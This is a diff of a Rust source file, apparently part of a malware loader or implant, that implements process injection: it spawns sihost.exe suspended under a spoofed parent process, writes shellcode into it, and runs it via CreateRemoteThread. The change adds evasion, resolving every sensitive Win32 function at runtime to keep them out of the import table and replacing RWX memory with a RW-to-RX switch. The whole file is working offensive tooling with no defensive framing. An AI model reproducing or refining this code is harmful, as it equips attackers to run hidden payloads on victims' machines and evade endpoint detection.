@@ -1,142 +1,176 @@
 // injection.rs
 // Spawns a sacrificial process with a spoofed parent PID, then injects
-// shellcode into it via VirtualAllocEx -> WriteProcessMemory -> CreateRemoteThread.
+// shellcode via VirtualAllocEx -> WriteProcessMemory -> CreateRemoteThread.
+// All sensitive Win32 functions are resolved dynamically at runtime via
+// dynload — none appear in the PE import table.
 
 use std::ffi::c_void;
 
-use windows::Win32::Foundation::{CloseHandle, HANDLE};
-use windows::Win32::System::Diagnostics::Debug::WriteProcessMemory;
-use windows::Win32::System::Memory::{
-    VirtualAllocEx, MEM_COMMIT, MEM_RESERVE, PAGE_EXECUTE_READWRITE,
-};
 use windows::Win32::System::Threading::{
-    CreateProcessW, CreateRemoteThread, DeleteProcThreadAttributeList,
-    InitializeProcThreadAttributeList, OpenProcess, UpdateProcThreadAttribute,
-    CREATE_SUSPENDED, EXTENDED_STARTUPINFO_PRESENT, LPPROC_THREAD_ATTRIBUTE_LIST,
-    PROCESS_ALL_ACCESS, PROCESS_INFORMATION, STARTUPINFOEXW, STARTUPINFOW,
+    PROCESS_INFORMATION, STARTUPINFOEXW, STARTUPINFOW,
+    LPPROC_THREAD_ATTRIBUTE_LIST,
+    CREATE_SUSPENDED, EXTENDED_STARTUPINFO_PRESENT,
 };
 
+use crate::dynload;
 use crate::utils::to_wide_null;
 
-// PROC_THREAD_ATTRIBUTE_PARENT_PROCESS = ProcThreadAttributeValue(0, FALSE, TRUE, FALSE)
-// = (0 & 0xFFFF) | 0x00020000 = 0x00020000
-const PARENT_PROCESS_ATTR: usize = 0x00020000;
+// PROC_THREAD_ATTRIBUTE_PARENT_PROCESS
+const PARENT_PROCESS_ATTR: usize  = 0x00020000;
+// Win32 constants (avoids pulling in windows crate features for these)
+const PROCESS_ALL_ACCESS:   u32  = 0x001FFFFF;
+const MEM_COMMIT:           u32  = 0x00001000;
+const MEM_RESERVE:          u32  = 0x00002000;
+const PAGE_READWRITE:       u32  = 0x04;
+const PAGE_EXECUTE_READ:    u32  = 0x20;
 
 /// Inject `shellcode` into a freshly spawned sacrificial process.
-/// The new process will appear in the process tree as a child of `parent_pid`
-/// (explorer.exe), not of our loader.
 pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
     unsafe {
-        // ── Step 1: Open a handle to the spoofed parent ──────────────────────
-        let parent_handle = OpenProcess(PROCESS_ALL_ACCESS, false, parent_pid)
-            .map_err(|e| format!("OpenProcess failed: {e}"))?;
+        // ── Resolve all APIs up front ─────────────────────────────────────────
+        let fn_open_process    = dynload::open_process()
+            .ok_or("resolve: OpenProcess")?;
+        let fn_close_handle    = dynload::close_handle()
+            .ok_or("resolve: CloseHandle")?;
+        let fn_virtual_alloc   = dynload::virtual_alloc_ex()
+            .ok_or("resolve: VirtualAllocEx")?;
+        let fn_write_mem       = dynload::write_process_memory()
+            .ok_or("resolve: WriteProcessMemory")?;
+        let fn_create_thread    = dynload::create_remote_thread()
+            .ok_or("resolve: CreateRemoteThread")?;
+        let fn_virtual_protect  = dynload::virtual_protect_ex()
+            .ok_or("resolve: VirtualProtectEx")?;
+        let fn_init_attr       = dynload::init_proc_thread_attr()
+            .ok_or("resolve: InitializeProcThreadAttributeList")?;
+        let fn_update_attr     = dynload::update_proc_thread_attr()
+            .ok_or("resolve: UpdateProcThreadAttribute")?;
+        let fn_delete_attr     = dynload::delete_proc_thread_attr()
+            .ok_or("resolve: DeleteProcThreadAttributeList")?;
+        let fn_create_process  = dynload::create_process_w()
+            .ok_or("resolve: CreateProcessW")?;
 
-        // ── Step 2: Build a PROC_THREAD_ATTRIBUTE_LIST ────────────────────────
-        // First call with null list just returns the required buffer size.
+        // ── Step 1: Open a handle to the spoofed parent ───────────────────────
+        let parent_handle = fn_open_process(PROCESS_ALL_ACCESS, 0, parent_pid);
+        if parent_handle.is_null() {
+            return Err("OpenProcess failed".into());
+        }
+
+        // ── Step 2: Size the PROC_THREAD_ATTRIBUTE_LIST buffer ────────────────
         let mut attr_size: usize = 0;
-        let _ = InitializeProcThreadAttributeList(
-            LPPROC_THREAD_ATTRIBUTE_LIST(std::ptr::null_mut()),
-            1, 0, &mut attr_size,
-        );
+        fn_init_attr(std::ptr::null_mut(), 1, 0, &mut attr_size);
 
         let mut attr_buf = vec![0u8; attr_size];
-        let attr_list = LPPROC_THREAD_ATTRIBUTE_LIST(attr_buf.as_mut_ptr() as *mut _);
+        let attr_list    = attr_buf.as_mut_ptr() as *mut c_void;
 
-        // Second call actually initialises the list in our buffer.
-        InitializeProcThreadAttributeList(attr_list, 1, 0, &mut attr_size)
-            .map_err(|e| format!("InitializeProcThreadAttributeList failed: {e}"))?;
+        if fn_init_attr(attr_list, 1, 0, &mut attr_size) == 0 {
+            let _ = fn_close_handle(parent_handle);
+            return Err("InitializeProcThreadAttributeList failed".into());
+        }
 
-        // Tell Windows: inherit this handle as the new process's parent.
-        UpdateProcThreadAttribute(
-            attr_list,
-            0,
-            PARENT_PROCESS_ATTR,
-            Some(&parent_handle as *const HANDLE as *const c_void),
-            std::mem::size_of::<HANDLE>(),
-            None,
-            None,
-        )
-        .map_err(|e| format!("UpdateProcThreadAttribute failed: {e}"))?;
+        // ── Step 3: Set the spoofed parent ────────────────────────────────────
+        if fn_update_attr(
+            attr_list, 0, PARENT_PROCESS_ATTR,
+            &parent_handle as *const *mut c_void as *const c_void,
+            std::mem::size_of::<*mut c_void>(),
+            std::ptr::null_mut(), std::ptr::null_mut(),
+        ) == 0 {
+            fn_delete_attr(attr_list);
+            let _ = fn_close_handle(parent_handle);
+            return Err("UpdateProcThreadAttribute failed".into());
+        }
 
-        // ── Step 3: Populate STARTUPINFOEXW ──────────────────────────────────
-        // cb must be sizeof(STARTUPINFOEXW) — this tells CreateProcessW
-        // that we are passing the extended struct, not just STARTUPINFOW.
+        // ── Step 4: Populate STARTUPINFOEXW ──────────────────────────────────
         let mut si_ex: STARTUPINFOEXW = std::mem::zeroed();
-        si_ex.StartupInfo.cb = std::mem::size_of::<STARTUPINFOEXW>() as u32;
-        si_ex.lpAttributeList = attr_list;
+        si_ex.StartupInfo.cb  = std::mem::size_of::<STARTUPINFOEXW>() as u32;
+        si_ex.lpAttributeList = LPPROC_THREAD_ATTRIBUTE_LIST(attr_list as *mut _);
 
         let mut pi: PROCESS_INFORMATION = std::mem::zeroed();
 
-        // ── Step 4: Spawn sacrificial process (suspended, spoofed parent) ────
-        // sihost.exe — Shell Infrastructure Host. Runs per user session,
-        // not a COM surrogate, no ACG/dynamic code policy restrictions.
+        // ── Step 5: Spawn sacrificial process (suspended, spoofed parent) ─────
         let mut target_path = to_wide_null("C:\\Windows\\System32\\sihost.exe");
+        let flags = CREATE_SUSPENDED.0 | EXTENDED_STARTUPINFO_PRESENT.0;
 
-        CreateProcessW(
-            None,
-            windows::core::PWSTR(target_path.as_mut_ptr()),
-            None,
-            None,
-            false,
-            EXTENDED_STARTUPINFO_PRESENT | CREATE_SUSPENDED,
-            None,
-            None,
-            // Cast &STARTUPINFOEXW -> *const STARTUPINFOW.
-            // Safe: STARTUPINFOEXW starts with STARTUPINFOW, cb signals extended.
+        if fn_create_process(
+            std::ptr::null(),
+            target_path.as_mut_ptr(),
+            std::ptr::null(), std::ptr::null(),
+            0, flags,
+            std::ptr::null(), std::ptr::null(),
             &si_ex as *const STARTUPINFOEXW as *const STARTUPINFOW,
             &mut pi,
-        )
-        .map_err(|e| format!("CreateProcessW failed: {e}"))?;
+        ) == 0 {
+            fn_delete_attr(attr_list);
+            let _ = fn_close_handle(parent_handle);
+            return Err("CreateProcessW failed".into());
+        }
 
-        // ── Step 5: Allocate RWX memory in the remote process ─────────────────
-        // donut shellcode with -e 3 (encrypted) self-modifies at startup to
-        // decrypt itself — it requires write access during execution. RW→RX
-        // promotion breaks this. RWX is unavoidable until a non-self-modifying
-        // shellcode format replaces donut.
-        let remote_mem = VirtualAllocEx(
-            pi.hProcess,
-            None,
+        // ── Step 6: Allocate RW memory in the remote process ──────────────────
+        let remote_mem = fn_virtual_alloc(
+            pi.hProcess.0 as *mut c_void,
+            std::ptr::null_mut(),
             shellcode.len(),
             MEM_COMMIT | MEM_RESERVE,
-            PAGE_EXECUTE_READWRITE,
+            PAGE_READWRITE,
         );
 
         if remote_mem.is_null() {
+            fn_delete_attr(attr_list);
+            let _ = fn_close_handle(parent_handle);
+            let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+            let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
             return Err("VirtualAllocEx failed".into());
         }
 
-        // ── Step 6: Write shellcode into the remote process ───────────────────
-        WriteProcessMemory(
-            pi.hProcess,
+        // ── Step 7: Write shellcode into the remote process ───────────────────
+        if fn_write_mem(
+            pi.hProcess.0 as *mut c_void,
             remote_mem,
             shellcode.as_ptr() as *const c_void,
             shellcode.len(),
-            None,
-        )
-        .map_err(|e| format!("WriteProcessMemory failed: {e}"))?;
+            std::ptr::null_mut(),
+        ) == 0 {
+            fn_delete_attr(attr_list);
+            let _ = fn_close_handle(parent_handle);
+            let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+            let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
+            return Err("WriteProcessMemory failed".into());
+        }
 
-        // ── Step 7: Kick off execution ────────────────────────────────────────
-        // Transmute the remote memory address into a thread start function pointer.
+        // ── Step 8: Transition memory to RX (no longer writable) ─────────────
+        let mut old_protect: u32 = 0;
+        if fn_virtual_protect(
+            pi.hProcess.0 as *mut c_void,
+            remote_mem,
+            shellcode.len(),
+            PAGE_EXECUTE_READ,
+            &mut old_protect,
+        ) == 0 {
+            fn_delete_attr(attr_list);
+            let _ = fn_close_handle(parent_handle);
+            let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+            let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
+            return Err("VirtualProtectEx failed".into());
+        }
+
+        // ── Step 9: Kick off execution ────────────────────────────────────────
         let thread_start: unsafe extern "system" fn(*mut c_void) -> u32 =
             std::mem::transmute(remote_mem);
 
-        CreateRemoteThread(
-            pi.hProcess,
-            None,
+        fn_create_thread(
+            pi.hProcess.0 as *mut c_void,
+            std::ptr::null(),
             0,
             Some(thread_start),
-            None,
+            std::ptr::null(),
             0,
-            None,
-        )
-        .map_err(|e| format!("CreateRemoteThread failed: {e}"))?;
+            std::ptr::null_mut(),
+        );
 
-        // ── Step 8: Clean up handles ──────────────────────────────────────────
-        DeleteProcThreadAttributeList(attr_list);
-        // attr_buf (the backing allocation) drops here automatically
-        let _ = CloseHandle(parent_handle);
-        let _ = CloseHandle(pi.hProcess);
-        let _ = CloseHandle(pi.hThread);
+        // ── Step 10: Clean up ─────────────────────────────────────────────────
+        fn_delete_attr(attr_list);
+        let _ = fn_close_handle(parent_handle);
+        let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+        let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
 
         Ok(())
     }
